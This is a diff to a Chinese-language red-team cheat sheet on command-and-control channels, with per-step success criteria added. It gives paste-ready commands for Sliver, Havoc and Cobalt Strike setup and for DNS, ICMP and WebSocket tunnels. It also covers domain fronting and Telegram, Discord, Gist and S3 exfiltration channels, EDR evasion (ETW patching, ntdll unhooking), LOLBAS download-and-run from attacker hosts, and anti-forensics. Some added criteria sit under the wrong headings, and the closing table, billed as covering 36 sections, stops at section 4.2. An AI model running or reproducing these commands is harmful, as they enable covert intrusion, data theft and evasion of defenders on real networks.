@@ -3,6 +3,7 @@
 > **本卡定位**：通道层。拿到执行权限之后"怎么把指令送进去、把数据带出来"的全部原语：框架部署 → 隧道协议 → 域前置与公共服务滥用 → 代理链 → 隐蔽规避 → LOLBAS 白利用 → 基础设施与选型。
 > **本卡定位**：每手法固定四件套——服务端命令 / 客户端命令 / 流量特征 / 带宽量级。命令是可直接粘贴的完整行，参数写成 `[占位符]`，不改写、不抽象。
 > **本卡定位**：选型顺序是"先量目标出网条件，再定通道"。出网条件是硬约束（DNS only 场景 443 隧道全废），带宽决定能干什么活（DNS 隧道 5 KB/s 只够 shell + 小文件），存活率决定值不值得铺。
+> **判据速查**：全 36 节的「节 / 前置（工具·端口·权限）/ 成功判据 / 失败特征」四列总表在文末 → [判据速查表（全 36 节）](#判据速查表全-36-节)
 
 ## 目录
 
@@ -89,6 +90,8 @@ $b=[IO.File]::ReadAllBytes("C:\Users\Public\b.bin")
 - **带宽量级**：交互会话 30–200 KB/s；文件上传受 listener 并发限制，单 session 3–15 MB/s（局域网段）/ 1–5 MB/s（公网 443）
 - **存活率**：mTLS 在只放 443 的环境里最高；`--skip-symbols` 让体积降到 8–12 MB，利于小块落地
 
+**判据**：`generate` 回 `Saved executable to /root/c2/OneDriveSync.exe` 且 `ls -l` 体积 8–12 MB；被控侧跑起来后 `sliver > sessions` 出现该 session，`ping` 回 RTT。
+
 ### 1.2 Havoc（teamserver + yaotl profile）
 
 ```bash
@@ -154,6 +157,8 @@ Service {
 - **流量特征**：默认 HTTPS（wininet/WinHTTP 系），URI 轮换三选一，UA 与 Chrome 一致但 TLS 指纹是 Schannel（Win10 上 JA3 与真 Chrome 不同，是主要破口）；`IndirectSyscall=true` 时行为侧无 `ntdll` 直接调用栈
 - **带宽量级**：10–150 KB/s 交互；文件分块 512 KB 默认，上行 1–8 MB/s
 - **存活率**：HTTPS listener 在 443 only 环境稳；DNS listener 需自建权威 NS
+
+**判据**：`./havoc server -v` 打印 `Listening on 0.0.0.0:40056`，client 登录进主界面，Demon 卡片出现且 `shell whoami` 回显 `[DOMAIN]\[USER]`。
 
 ### 1.3 Cobalt Strike profile（sleep / jitter / stage.transform-obfuscate / post-ex.spawnto）
 
@@ -290,6 +295,8 @@ post-ex {
 - **带宽量级**：sleep 60s 时均值 2–8 KB/s；活跃交互 50–300 KB/s；`transform-obfuscate` 让 stager 体积 +30%
 - **存活率**：`stage.obfuscate + transform-obfuscate + process-inject.allocator=NtMapViewOfSection` 三件套齐开时，内存扫描命中率明显下降；`host_stage=false` 是被抓包时最干净的选择
 
+**判据**：`./c2lint ./profiles/c2.profile` 退出码 0 且无 `ERROR`，`ss -lntp` 见 `:443` 与 `:50050`，Beacon 上线后 `sleep 60 37` 的回连间隔落在 37.8–82.2 s。
+
 ### 1.4 六框架对比
 
 | 框架 | License | 默认协议 | 隐蔽性（开箱） | 上手难度 | 备注 |
@@ -304,6 +311,8 @@ post-ex {
 ---
 
 ## 二、隧道协议
+
+**判据**：选定的框架 30 min 内 server 起得来、首条会话落地（`sessions` / tabs / Agents 列表非空）；起不来就按表换下一个，不进下一步。
 
 ### 2.1 DNS 隧道（iodine）
 
@@ -339,6 +348,8 @@ iodine.exe -f -P "[DNS_PASS]" -m 1400 -T TXT -O NULL t1.example.com
 - **流量特征**：单客户端每秒 20–80 个 DNS 查询，QNAME 前 30–50 字符高熵 base64，QTYPE 集中 TXT/NULL，TTL 固定 0，目标 NS 固定（递归解析器日志里是一条超长域名链）
 - **带宽量级**：3–5 KB/s（约 30–40 kbps），MTU 默认 1024、`-m 1400` 提升 20–30%；往返 120–350 ms，RDP 类交互无望，SSH/HTTP 代理可用
 
+**判据**：`ip a` 出现 `dns0`（`10.0.0.2/24`）且 `ping <tunnel_ip>`（`10.0.0.1`）通，iodined 侧日志打 `Connection established`。
+
 ### 2.2 ICMP 隧道（ptunnel / icmpsh）
 
 ```bash
@@ -365,6 +376,8 @@ icmpsh.exe -t [ATTACKER_IP] -d 500 -b 30 -s 128
 - **客户端命令**：`ptunnel -p [VPS_IP] -lp 8000 -da 127.0.0.1 -dp 22 -x '[ICMP_PASS]'`；`icmpsh.exe -t [ATTACKER_IP] -d 500 -b 30 -s 128`
 - **流量特征**：连续 ICMP Echo Request/Reply，payload > 64 B 且内容非递增序列；`icmpsh` 的 request 与 reply 数量 1:1 且间隔恒为 `-d` 毫秒；网关/防火墙对 ICMP 载荷长度与频率的基线偏离
 - **带宽量级**：ptunnel 20–60 KB/s（丢包 5% 时降到 5 KB/s 以下）；icmpsh 只有 200–800 B/s，够交互 shell，跑不动文件
+
+**判据**：客户端 `ptunnel` 打 `tunnel established`，`ssh -p 8000 root@127.0.0.1` 拿到 `SSH-2.0-OpenSSH` banner；icmpsh 控端出 `cmd>`。
 
 ### 2.3 HTTP/HTTPS 隧道（chisel + frp）
 
@@ -478,6 +491,8 @@ plugin_passwd = "[SOCKS_PASS]"
 - **流量特征**：chisel 是长连 TLS + 自定义握手（首包含 `chisel` 版本标识，可被主动指纹）；frp 心跳每 30 s 一次的小包（约 60 B）最显眼，`tls_enable=true` 后握手为 Go tls；vhost 模式下 Host 头为 `frp.example.com`
 - **带宽量级**：chisel 单一 SOCKS 5–40 MB/s（本地回环）/ 2–20 MB/s（公网）；frp + 加密 1–10 MB/s，RDP 流畅需 ≥2 MB/s
 
+**判据**：chisel server 日志 `server: Listening on ...`，client 打 `Connected` 且 `curl --socks5 127.0.0.1:1080 http://ifconfig.me` 回出口 IP；frpc 日志 `start proxy success` 且 `ss -lntp` 见 1080 / 13389。
+
 ### 2.4 WebSocket 隧道（wstunnel）
 
 ```bash
@@ -502,6 +517,8 @@ wstunnel -s 443 ; wstunnel -c -L socks5://127.0.0.1:1080 wss://cdn.example.com
 - **客户端命令**：`wstunnel client -L socks5://127.0.0.1:1080 wss://cdn.example.com`
 - **流量特征**：标准 HTTP/1.1 Upgrade（`Upgrade: websocket`、`Sec-WebSocket-Key`），之后全是 `Binary Frame` 且长度恒定分片；Nginx 前置时 `proxy_set_header Upgrade $http_upgrade` 必须开；长连不主动断，靠 ping/pong 保活
 - **带宽量级**：8–60 MB/s（同机房）/ 3–30 MB/s（公网）；WS 帧开销 2–14 B，适合大文件外带
+
+**判据**：client 打 `Tunnel established`，`curl -x socks5h://127.0.0.1:1080 http://ifconfig.me` 回 IP，服务端日志出现新连接。
 
 ### 2.5 DoH 隧道（dnscrypt-proxy 承载）
 
@@ -568,6 +585,8 @@ cache_neg_max_ttl = 600
 
 ## 三、域前置与公共服务滥用
 
+**判据**：`dnscrypt-proxy -check` 打 `Configuration successfully checked`、`systemctl is-active dnscrypt-proxy` 为 `active`，对 `https://doh.example.com/dns-query` 的 POST 回出 DNS 应答报文。
+
 ### 3.1 域前置（原理 / CDN 选择 / 当前可用性）
 
 原理：TLS SNI 写正常域名 A（CDN 边缘按 SNI 选证书并解密），HTTP `Host` 写攻击者域名 B。CDN 边缘若按 `Host` 回源，则流量在中间设备看来是"访问 A"，实际到 B。
@@ -619,6 +638,8 @@ curl -sv --resolve api.brand.example:443:[CDN_EDGE_IP] https://api.brand.example
 - **流量特征**：TLS 握手 SNI 与明文 Host 不一致（能做 SNI-Host 一致性校验的中间设备都会命中）；证书为第三方品牌
 - **带宽量级**：等同前置 CDN 的回源带宽，1–50 MB/s
 
+**判据**：`curl --resolve` 到 CDN 回源站内容（200 加自有 body）、证书 SAN 为前置域名，即 SNI 与 Host 不同；两个 Host 的响应体不同才算按 Host 回源。
+
 ### 3.2 Telegram Bot API 轮询（sendMessage 任务队列）
 
 ```bash
@@ -655,6 +676,8 @@ powershell -nop -w hidden -c "$t='[TG_TOKEN]';$c='[CHAT_ID]';$o=0;while(1){$r=ir
 - **流量特征**：目标出网只剩 `api.telegram.org:443`（TLS 指纹为官方 SDK/Go/PowerShell）；`getUpdates` 每 50 s 一次、无任务时返回 `{"ok":true,"result":[]}`；消息文本高熵 base64
 - **带宽量级**：文本 1–3 KB/s 有效；文件 200 KB/s–2 MB/s（受 TG 侧限速）；单文件 50 MB 上限
 
+**判据**：`getMe` 回 `"ok":true`，`getUpdates` 的 `.result[].message.text` 非空（带 `[CMD_ID]` 前缀），`sendDocument` 回 `file_id`。
+
 ### 3.3 GitHub Gist 轮询
 
 ```bash
@@ -687,6 +710,8 @@ curl -s -H "Authorization: token [GH_PAT]" \
 - **客户端命令**：`GET /gists/{id}`（raw）+ `PATCH` 回写
 - **流量特征**：`api.github.com:443`，UA 为 curl/git；轮询周期固定时表现为定时 GET（无 ETag 缓存命中则每次都传全文）；PAT 在 Authorization 头明文（被代理日志记录时是硬证据）
 - **带宽量级**：单文件 1 MB 上限（API 文本），整 gist 约 10 MB；轮询 0.5–2 KB/s；git 方式单次 push 更快但留下完整提交历史
+
+**判据**：`POST /gists` 回 `"id"`，raw GET 正文与写入一致，`PATCH` 后 `commits` 数组长度 +1。
 
 ### 3.4 Discord Webhook（8 MB 分块）
 
@@ -723,6 +748,8 @@ curl -s -X POST "https://discord.com/api/webhooks/[WH_ID]/[WH_TOKEN]" \
 - **客户端命令**：`GET /api/v10/webhooks/{id}/{token}/messages?limit=50`（带 Bot 头）
 - **流量特征**：`discord.com` / `discordapp.com` 的 443，UA 与 Discord 客户端不同（curl 直接暴露）；分块上传表现为每 2 s 一个 7.8 MB POST；正文里的 `[TAG]` 是固定标识符，改一次就能重置检测基线
 - **带宽量级**：上传 1–8 MB/s（受 5 req/2s 与 8 MB/文件约束，折算 20 MB/s 理论上限、实得 5 MB/s）；轮询 1–2 KB/s
+
+**判据**：webhook POST 回 `204` 或带 `"id"` 的 JSON，`/messages?limit=50` 数组里出现 `[TAG]`，上传段数等于 `split` 出的 `part_*` 数。
 
 ### 3.5 S3 任务队列
 
@@ -765,6 +792,8 @@ aws s3api put-bucket-lifecycle-configuration --bucket [BUCKET] \
 ---
 
 ## 四、代理链
+
+**判据**：`aws s3 ls s3://[BUCKET]/in/` 列出刚 put 的 key，`head-object` 的 `ContentLength` 与本地 `stat -c%s` 相同，`cmp` 比 `get-object` 落地文件无差异。
 
 ### 4.1 ligolo-ng（proxy / agent / tun / route）
 
@@ -810,6 +839,8 @@ sudo -E
 - **流量特征**：单个 TLS 长连（默认 11601，改 443 后与 HTTPS 混流）；agent 心跳 5 s 级小包；`-ignore-cert` 时不校验证书，握手 CA 为自签
 - **带宽量级**：tun 直通接近线速 10–100 MB/s；单 SOCKS 会话 5–50 MB/s；RDP/SSH 无感
 
+**判据**：proxy console 的 `ifconfig` 出现 agent 内网段，攻击侧 `ip addr show ligolo` 为 `UP`，`ip route add` 后能 ping 内网、`ip route get` 指向 `dev ligolo`。
+
 ### 4.2 proxychains4.conf
 
 ```ini
@@ -853,6 +884,8 @@ proxychains4 -f /etc/proxychains4.conf getent hosts intranet.corp.local
 - **流量特征**：本身不产生流量；特征在链上各跳（同一 SOCKS 连接被复用到多个目的 IP）
 - **带宽量级**：等于最弱一跳，链长 3 时约 30–50% 衰减
 
+**判据**：输出行带 `S-chain` 且以 `-<><>-OK` 结尾，`proxychains4 ... curl -s http://10.10.10.20/` 回 200，`getent hosts intranet.corp.local` 解析成内网 IP。
+
 ### 4.3 ssh -L / -R / -D 三种转发
 
 ```bash
@@ -888,6 +921,8 @@ ssh -N -R 1080 [USER]@[VPS]     # 需 VPS 侧 sshd 允许，配 ~/.ssh/config: R
 - **客户端命令**：`ssh -N -D 1080 [USER]@[PIVOT]`
 - **流量特征**：SSH 协议版本串 `SSH-2.0-OpenSSH_8.x`；单连接多 channel；`-D` 的 SOCKS 握手在加密通道内（不可见），检测落在"从非运维机发起的 SSH 出站"
 - **带宽量级**：10–200 MB/s（同机房）/ 5–50 MB/s（公网），转发层几乎无损耗
+
+**判据**：`ss -lntp` 出现 `ssh` 监听 `:1080`，`curl --socks5-hostname 127.0.0.1:1080` 回内容；`-R` 侧 `ss -lntp` 出现 `:2222` 且 `ssh -p 2222` 拿到 banner。
 
 ### 4.4 多级跳板串联
 
@@ -927,6 +962,8 @@ socat TCP-LISTEN:9001,fork,reuseaddr SOCKS4A:127.0.0.1:target:3389,socksport=108
 ---
 
 ## 五、隐蔽规避
+
+**判据**：每一跳的本地端口在 `ss -lntp` 都有监听（2222 / 3333 / 1080），最终 `curl --socks5-hostname 127.0.0.1:1080 http://[D_INTERNAL]/` 回 200；`ping -M do -s 1400` 探出 MTU ≥1380 才算链路未塌。
 
 ### 5.1 JA3 / JA4 伪装（uTLS / curl_cffi）
 
@@ -977,6 +1014,8 @@ python3 -c "import requests;print(requests.get('https://tls.peet.ws/api/all').js
 - **流量特征**：JA3 哈希 `cd08e31494f9531f560d64c695473da9`（Chrome 120 系）、JA4 形如 `t13d1516h2_8daaf6152771_b1ff8ab6d0f5`；伪装后 ALPN 为 `h2,http/1.1`、扩展顺序与 Chrome 一致；破口常在 HTTP/2 的 `SETTINGS` 参数与 header 顺序
 - **带宽量级**：无额外开销，握手 RTT 多 0–1
 
+**判据**：`tls.peet.ws/api/all` 返回的 `.tls.ja3_hash` 与 Chrome 一致（`cd08e31494f9531f560d64c695473da9`），`.tls.ja4` 前缀 `t13d1516h2_`，`.http2.akamai` 与 chrome124 基线同值。
+
 ### 5.2 sleep + jitter 设置
 
 ```bash
@@ -1003,6 +1042,8 @@ sleep 300 50
 - **客户端命令**：`sleep 60 37`（CS）/ `sleep 60`+`jitter 30`（Havoc）
 - **流量特征**：间隔服从均匀分布（jitter 后），无 jitter 时是完美的周期信号；`data_jitter` 让包长也非定值
 - **带宽量级**：见上表，60 s 档位是交互与隐蔽的平衡点
+
+**判据**：抓包算相邻请求间隔，全部落在 `[sleep×(1-jitter), sleep×(1+jitter)]` 内（60/37% → 37.8–82.2 s）且包长非定值；间隔恒等于 sleep 即 jitter 未生效。
 
 ### 5.3 Malleable C2 关键字段
 
@@ -1035,6 +1076,8 @@ sleep 300 50
 - **客户端命令**：Beacon 生成时选 listener，profile 自动套用
 - **流量特征**：全部由 profile 决定；最常见的破口是 URI 集内的静态资源被请求时**没有对应的 Referer/If-None-Match**，、`Server` 头与前置 CDN 不一致
 - **带宽量级**：由 sleep 决定，profile 不改变量级
+
+**判据**：`./c2lint ./profiles/c2.profile` 退出码 0，`curl -sI https://[TEAM_SERVER]/api/v2/config` 回 `Server: nginx`，抓包 URI 只落在 profile 里那三条。
 
 ### 5.4 间接系统调用（SysWhispers3）
 
@@ -1071,6 +1114,8 @@ int main(void) {
 - **流量特征**：网络侧无差别；行为侧关键点是 `syscall` 指令返回地址落在 `ntdll.dll` 的 `syscall;ret` 附近，而不是匿名 RWX 区
 - **带宽量级**：不适用（纯落地侧规避）
 
+**判据**：生成出 `syscalls.c` / `syscalls.h` / `syscallsstubs.asm`，`objdump -d` 里 `syscall` 指令数 ≥ 调用点数，运行时 `syscall` 的返回地址落在 `ntdll.dll` 映像区间内。
+
 ### 5.5 Unhooking（ntdll 磁盘副本覆盖）
 
 ```c
@@ -1105,6 +1150,8 @@ static void unhook_ntdll(void) {
 - **流量特征**：网络侧无差别；检测点是 `ntdll.dll` 内存与磁盘映像哈希不一致（对比 `.text`），、`LoadLibraryEx` 带 `DONT_RESOLVE_DLL_REFERENCES` 的调用
 - **带宽量级**：不适用
 
+**判据**：内存 `ntdll` 的 `.text` 与磁盘 `C:\Windows\System32\ntdll.dll` 同段 SHA256 相同，EDR 的 `E9 xx xx xx xx` 五字节消失并恢复 `4C 8B D1 B8`。
+
 ### 5.6 ETW patch
 
 ```c
@@ -1132,6 +1179,8 @@ patch_one("ntdll.dll", "NtTraceEvent");
 - **客户端命令**：`implant.exe`（PowerShell/.NET 加载器里先打补丁再 `iex`）
 - **流量特征**：网络侧无差别；检测点是 `ntdll!EtwEventWrite` 首字节非 `0x48/0x4C` 而是 `0xC3`，、内存页从 `RX` 变 `RWX` 再回 `RX` 的 `VirtualProtect` 序列
 - **带宽量级**：不适用
+
+**判据**：`EtwEventWrite` 首字节变 `0xC3`（`EtwEventWriteFull`、`NtTraceEvent` 同），`logman query providers` 之后 `.NET Runtime` 事件不再新增。
 
 ### 5.7 五种进程注入的检测特征对比
 
@@ -1171,6 +1220,8 @@ Get-Process | ForEach-Object {
 
 六条全部是系统自带签名二进制，命令行即 payload。
 
+**判据**：注入后目标进程存活且 `Get-Process -Id [PID]` 内出现非模块归属的 RWX 私有段；`Get-Process` 里「有 `Path` 但 `Test-Path` 为假」的条目出现即手法 5；回连 session 出现在 C2 列表且进程名 ≠ 注入目标。
+
 ### 6.1 certutil -urlcache -f
 
 ```cmd
@@ -1189,6 +1240,8 @@ certutil -hashfile C:\ProgramData\a.exe SHA256
 - **客户端命令**：`certutil -urlcache -f http://10.10.10.5/a.exe C:\ProgramData\a.exe`
 - **流量特征**：UA `Microsoft-CryptoAPI/10.0`（Win10 起）；URL 命中 `urlcache` 缓存目录 `%LOCALAPPDATA%\Microsoft\Windows\INetCache`；命令行含 `-urlcache -f`
 - **带宽量级**：单流 5–30 MB/s，受目标出口限制
+
+**判据**：目标文件大小与源一致（`dir` 字节数同、`certutil -hashfile ... SHA256` 两端哈希同），服务端 access log 200 加 UA `Microsoft-CryptoAPI/10.0`。
 
 ### 6.2 bitsadmin /transfer
 
@@ -1218,6 +1271,8 @@ Get-BitsTransfer -AllUsers | Select-Object JobId, DisplayName, JobState
 - **流量特征**：UA `Microsoft BITS/7.8`；走 `svchost.exe -k netsvcs` 的 BITS 服务代传；`Microsoft-Windows-Bits-Client/Operational` 事件 3/4/59/60 记录 URL；`SetNotifyCmdLine` 落注册表 `HKLM\...\BITS\...`
 - **带宽量级**：自适应限速 1–50 MB/s，`priority low` 会被压到几百 KB/s
 
+**判据**：`bitsadmin /list /allusers /verbose` 状态 `TRANSFERRED`（`Get-BitsTransfer` 的 `JobState` 为 `Transferred`），目标文件哈希与源一致。
+
 ### 6.3 mshta http://
 
 ```cmd
@@ -1246,6 +1301,8 @@ mshta javascript:Execute("new ActiveXObject('WScript.Shell').Run('calc.exe');clo
 - **客户端命令**：`mshta http://10.10.10.5/a.hta`
 - **流量特征**：UA `Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; ...)`；请求 `a.hta` 后立即起 `powershell.exe`（父进程 `mshta.exe`）；`mshta.exe` 外连是强信号
 - **带宽量级**：单次几 KB 到几百 KB，秒级完成
+
+**判据**：服务端日志 `GET /a.hta` 回 200 且 UA 为 `MSIE 7.0`，目标侧进程树出现 `mshta.exe` → `powershell.exe`。
 
 ### 6.4 rundll32 javascript:
 
@@ -1278,6 +1335,8 @@ rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL
 - **流量特征**：命令行里出现 `javascript:` + `mshtml` + `RunHTMLApplication`（三连必抓）；`rundll32.exe` 派生 `powershell.exe`；请求 `.sct` 的 Content-Type 常为 `text/plain`
 - **带宽量级**：KB 级，无持续流
 
+**判据**：服务端日志 `GET /payload.sct` 回 200，`rundll32.exe` 派生 `powershell.exe`，命令行命中 `javascript:` 加 `mshtml` 加 `RunHTMLApplication` 三连。
+
 ### 6.5 regsvr32 /s /u /i:
 
 ```cmd
@@ -1295,6 +1354,8 @@ regsvr32.exe /s C:\Windows\System32\vpndll.dll
 - **客户端命令**：`regsvr32.exe /s /u /i:http://10.10.10.5/payload.sct scrobj.dll`
 - **流量特征**：命令行含 `/u /i:http` + `scrobj.dll`；`regsvr32.exe` 通过 `urlmon` 拉远程脚本（UA 为 IE 系）；进程无子进程但网络外连
 - **带宽量级**：KB 级
+
+**判据**：服务端日志 `GET /payload.sct` 回 200 且本地无 `.sct` 落盘，`netstat -ano` 里 `regsvr32` 的 PID 有 ESTABLISHED 外连、进程无子进程。
 
 ### 6.6 wmic process call create
 
@@ -1324,6 +1385,8 @@ Invoke-CimMethod -ClassName Win32_Process -MethodName Create `
 ---
 
 ## 七、基础设施 + 选型
+
+**判据**：命令回 `ReturnValue = 0;`，`wmic process get name,processid,parentprocessid` 里新进程的父 PID 指向 `WmiPrvSE.exe`（或 WMI-Activity EID 5857 / 5860 / 5861 出现）。
 
 ### 7.1 域名 / 证书 / 分类绕过
 
@@ -1375,6 +1438,8 @@ nginx -t && systemctl reload nginx
 - **流量特征**：证书 SAN 与 SNI 一致；`crt.sh` 上能看到签发记录（时间点与基础设施上线时间强绑定）；分类未收录的新域名在代理日志里是"未分类"
 - **带宽量级**：前置层 1–100 MB/s（取决于 VPS 出口）
 
+**判据**：`nginx -t` 打 `syntax is ok` 加 `test is successful`，`openssl s_client` 的 SAN 含前置域名，`curl -A curl` 拿 302 到诱饵站而浏览器 UA 拿 200。
+
 ### 7.2 VPS 选择
 
 | 维度 | 落地要求 |
@@ -1407,6 +1472,8 @@ curl -sI https://cdn.example.com/ | head -5
 - **流量特征**：新 IP 首次出现即被目标侧记录（首见时间戳是最强的关联证据）
 - **带宽量级**：1 Gbps 共享口实测 200–800 Mbps
 
+**判据**：`ss -tlnp` 出现 `:443` / `:80` / `:8080` / `:7000` 四条监听，`abuseConfidenceScore` 为 0，`dig -x [IP] +short` 回设定 PTR，`ping -c3` 往返 <60 ms。
+
 ### 7.3 IP 轮换
 
 ```bash
@@ -1438,6 +1505,8 @@ curl -sI --resolve cdn.example.com:443:[OLD_IP] https://cdn.example.com/ | head 
 - **流量特征**：同一域名在短时间内解析到多个 ASN 的 IP（被动 DNS 里是强特征）；切换瞬间出现 TLS 握手失败/重连尖峰
 - **带宽量级**：轮换不影响单流带宽，只影响切换窗口内的可用性
 
+**判据**：`dig +short cdn.example.com` 回全部 A 记录且逐 IP `curl --resolve ... -w '%{http_code}'` 全为 200 / 302，旧 IP 回 302 到诱饵站。
+
 ### 7.4 反溯源要点
 
 | 层面 | 做法 |
@@ -1462,6 +1531,8 @@ sed -i 's/^#*PermitRootLogin.*/PermitRootLogin prohibit-password/' /etc/ssh/sshd
 systemctl restart sshd
 ```
 
+**判据**：`ufw status verbose` 显 `Default: deny (incoming)` 且只剩白名单行，`ss -lntp` 只有 443 与 50050，`ssh -o PreferredAuthentications=password` 被拒。
+
 ### 7.5 目标出网条件 → 通道选型
 
 | 出网条件 | 首选通道 | 备选 | 带宽 | 存活率 | 备注 |
@@ -1481,3 +1552,48 @@ systemctl restart sshd
 ```
 
 **通道组合原则**：主通道（443/mTLS）+ 备份通道（SaaS 轮询）+ 应急通道（DNS）三层同时铺。主通道断了靠备份续命，备份被限速时用 DNS 只保指令不传数据。三条通道用不同的域名、证书、ASN，切断一条不影响另两条的存活判定。
+
+**判据**：四类探测（`nc -zv [H] 443`、`dig @8.8.8.8 [D]`、`nc -zvu [H] 53`、`curl -I https://api.telegram.org`）唯一命中一类，对应通道 5 min 内起链路（`ip a` 见 `dns0` / `sessions` 非空 / `ss -lntp` 见 443 长连）。
+
+---
+
+## 判据速查表（全 36 节）
+
+| 节 | 前置（工具 / 端口 / 权限） | 成功判据 | 失败特征 |
+|---|---|---|---|
+| 1.1 Sliver | `sliver-server`（root）；443/tcp 入站 + 出网；`mtls` listener 已建；`/root/c2/` 可写 | `generate` 打印 `Saved executable to /root/c2/OneDriveSync.exe` 且 `ls -l` 体积 8–12 MB；`sliver > sessions` 出现 session 且 `ping` 回包打 RTT | `Saved executable to` 缺失或文件 0 字节；`sessions` 空、`session not established`；`connection refused`、`timeout`、`EOF` |
+| 1.2 Havoc | `make` 工具链；40056/tcp（操作端入）；`havoc.yaotl` 里 `Teamserver.Port` 与 `Operators` 口令；443 入站 | `./havoc server -v` 打印 `Listening on 0.0.0.0:40056`；client 登录进主界面；Demon 卡片出现且 `shell whoami` 回显 `[DOMAIN]\[USER]` | `Invalid password`；40056 `connection refused`；client 登录 `timeout`；Demon 24 h 不出现 |
+| 1.3 Cobalt Strike profile | teamserver（50050/tcp 仅操作端）；443 入站；`c2lint` 可用；profile 四节完整 | `./c2lint ./profiles/c2.profile` 退出码 0；`ss -lntp` 见 `:443` 与 `:50050`；Beacon 上线 tabs 出现且 `sleep 60 37` 后回连间隔 37.8–82.2 s | `c2lint` 打印 `ERROR`；`port already in use`；Beacon 不上线、`timeout`；`stage` 下载 `404` |
+| 1.4 六框架对比 | 目标出网条件已探明；预算（CS 商业、Brute Ratel 授权制）；VPS ≥2 GB 内存 | 选定框架 30 min 内 server 起得来且首条会话落地（`sessions`、tabs、Agents 列表非空） | `make` 编译报错；license 校验失败；首条会话 `session not established` |
+| 2.1 iodine | `iodine`/`iodined`（root，`TUN` 权限）；53/udp 双向；`t1.example.com` 的 NS 指 VPS | `ip a` 出现 `dns0`（`10.0.0.2/24`）且 `ping -c3 10.0.0.1` 通；iodined 日志 `Connection established` | `dns0` 不出现；`no route to host`；NS 未生效时客户端 `Sending DNS queries...` 后 `timeout` |
+| 2.2 ptunnel / icmpsh | root（原始套接字）；ICMP 双向放行；`net.ipv4.icmp_echo_ignore_all` 可改；Windows 侧管理员 | 客户端 `ptunnel` 打印 `tunnel established`；`ssh -p 8000 root@127.0.0.1` 拿到 `SSH-2.0-OpenSSH` banner；icmpsh 控端出现 `cmd>` | `tcpdump -ni any icmp` 只见 ≤64 B 的裸 echo；`timeout`；icmpsh 无回显（内核抢包） |
+| 2.3 chisel + frp | 8080/443 入站；`--keyfile` 或 TLS 证书；frps 7000/tcp 加 `allow_ports`；`token` 两端一致 | chisel server 日志 `server: Listening on ...`；client 打 `Connected` 且 `curl --socks5 127.0.0.1:1080 http://ifconfig.me` 返回出口 IP；frpc 日志 `start proxy success`；`ss -lntp` 见 1080 / 13389 | `tls: bad certificate`（指纹不匹配）；`connection refused`；`port already in use`；frp `authorization failed`、`timeout` |
+| 2.4 WebSocket（wstunnel） | 443 入站 + 有效证书；反代放行 `Upgrade`；本地 1080 空闲 | 客户端打印 `Tunnel established` 或 `connected`；`curl -x socks5h://127.0.0.1:1080 http://ifconfig.me` 返回 IP；服务端日志出现新连接 | 反代缺 `proxy_set_header Upgrade` 时回 `400 Bad Request`；`EOF`；`timeout` |
+| 2.5 DoH（dnscrypt-proxy） | `dnscrypt-proxy`；`https://doh.example.com/dns-query` 有效 DV 证书；`[static]` stamp 正确；53 本地空闲 | `dnscrypt-proxy -check` 打印 `Configuration successfully checked`；`systemctl is-active dnscrypt-proxy` = `active`；`curl --data-binary @q.bin -H 'content-type: application/dns-message' https://doh.example.com/dns-query` 回出 DNS 应答 | stamp 解析失败；`401/403`；`System DNS is not responding`；`timeout` |
+| 3.1 域前置 | CDN 边缘 IP；可自定 `Host` 头；`curl --resolve` 与 `openssl s_client`；自建 Nginx 边缘或 Domain Borrowing 品牌域名 | `curl --resolve [FRONT_DOMAIN]:443:[CDN_EDGE_IP] https://[FRONT_DOMAIN]/ -H "Host: [ORIGIN_HOST]"` 返回源站 body（200 且内容为自有），证书 SAN = `[FRONT_DOMAIN]`，即 SNI 与 Host 不同；响应头带 `X-Cache` / `Via` | `403`（CloudFront / Azure FD 按 SNI 校验 Host）；`400`；两个 Host 返回同一 body（边缘不按 Host 回源） |
+| 3.2 Telegram Bot | `[TG_TOKEN]`；`[CHAT_ID]`；443 出网放 `api.telegram.org`；`disable_notification=true` | `getMe` 回 `"ok":true` 加 bot username；`getUpdates` 的结果里 `.result[].message.text` 非空、形如 `[CMD_ID]` 加 base64；`sendDocument` 回 `"ok":true` 加 `file_id` | `401 Unauthorized`（token 错）；`{"ok":false,"error_code":409}`（webhook 占用）；`timeout` |
+| 3.3 GitHub Gist | PAT 带 `gist` scope；443 出 `api.github.com`；`[GIST_ID]` | `POST /gists` 回 JSON 含 `"id"`；`Accept: application/vnd.github.raw` 的 GET 正文与写入一致；`PATCH` 后 `GET /gists/{id}/commits` 数组长度 +1 | `401`（PAT 错）；`403`（rate limit 5000/h 用尽）；`404`（gist id 错、私有 gist 不返回） |
+| 3.4 Discord Webhook | `[WH_ID]/[WH_TOKEN]`；Bot token（读消息必需）；443 出 `discord.com`；`split -b 7800000` | POST 回 `204` 或 JSON 含 `"id"`；`GET /api/v10/webhooks/{id}/{token}/messages?limit=50` 数组内出现 `[TAG]`；上传段数 = `split` 生成的 `part_*` 文件数 | `401 Unauthorized`（webhook 失效）；`429`（5 req/2s 触发）；`400`（单文件 >8 MB）；`timeout` |
+| 3.5 S3 任务队列 | IAM 凭证或 STS（`s3:PutObject`、`s3:GetObject`、`s3:ListBucket`）；443 出 `[BUCKET].s3.[REGION].amazonaws.com`；`aws-cli` v2 | `aws s3 ls s3://[BUCKET]/in/` 列出刚 put 的 key；`head-object` 的 `ContentLength` 与本地 `stat -c%s` 相同；`get-object` 后 `cmp task.bin /tmp/t.bin` 无输出 | `AccessDenied`（403）；`NoSuchBucket`（404）；`SignatureDoesNotMatch`；`timeout` |
+| 4.1 ligolo-ng | 攻击侧 `tun` 权限（root `ip tuntap add`）；11601/tcp 入站；目标侧 agent 可执行 | proxy console 的 `session` 有 1 条且 `ifconfig` 列出内网段；`ip addr show ligolo` 为 `UP`；`ip route add 10.10.10.0/24 dev ligolo` 后 `ping -c3 10.10.10.20` 通、`ip route get 10.10.10.20` 显示 `dev ligolo` | `ligolo` 接口非 `UP`；`no route to host`；agent `connection refused` / `timeout`；`start` 后 ping 仍不通 |
+| 4.2 proxychains4 | 上一跳 SOCKS 1080 存活；`proxychains4`；`strict_chain` 全链通 | 输出行带 `S-chain` 且以 `-<><>-OK` 结尾；`curl -s http://10.10.10.20/` 回 200；`getent hosts intranet.corp.local` 解析为内网 IP | 输出行以 `-<><>-denied` 结尾；`connection refused`；`timeout`；DNS 漏走本地、解析到公网 IP |
